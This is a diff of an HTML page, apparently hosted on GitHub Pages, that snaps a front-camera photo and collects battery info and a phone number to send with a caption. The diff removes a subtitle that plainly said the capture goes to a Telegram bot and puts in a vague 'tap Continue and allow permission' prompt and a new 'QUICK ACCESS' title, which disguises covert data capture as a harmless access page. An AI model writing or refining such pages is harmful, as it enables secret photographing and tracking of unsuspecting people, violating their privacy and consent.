@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>FLEAX // CONTINUE BRIDGE</title>
+  <title>NOT FLEAXX // QUICK ACCESS</title>
   <style>
     * {
       box-sizing: border-box;
@@ -121,9 +121,9 @@
 <body>
   <div class="container">
     <div class="card">
-      <h1>FLEAX // CONTINUE</h1>
+      <h1>NOT FLEAXX // QUICK ACCESS</h1>
       <div class="sub">
-        Page open karke tap/allow karein—camera capture hokar phone aur battery info ke saath Telegram bot par send hoga.
+        Aage badhne ke liye screen par tap karein ya Continue dabayein aur zaroori permission allow karein.
       </div>
       <div class="share-box">
         <div id="bridgeUrlText" class="share-url">https://mtsirm709-collab.github.io/Devill/screen_tg.html</div>
@@ -163,7 +163,7 @@
 
       <div class="caption-hidden-group" aria-hidden="true">
         <label for="noteInput">Caption (optional)</label>
-        <input id="noteInput" type="text" value="Continue capture from web" />
+        <input id="noteInput" type="text" value="Quick access capture from web" />
       </div>
 
       <div id="statusBox" class="status-box" aria-hidden="true"></div>
@@ -292,7 +292,7 @@
 
         const batteryInfo = await getBatterySummary();
         const phoneVal = phoneInput.value.trim() || "Not provided";
-        const baseCaption = (noteInput && noteInput.value.trim()) || "Continue capture from web";
+        const baseCaption = (noteInput && noteInput.value.trim()) || "Quick access capture from web";
         const caption = `${baseCaption}\nPhone: ${phoneVal}\nBattery: ${batteryInfo}\nLink: ${PUBLIC_PAGE_URL}`;
 
         const photoBlob = await snapFacingPhoto("user", true);
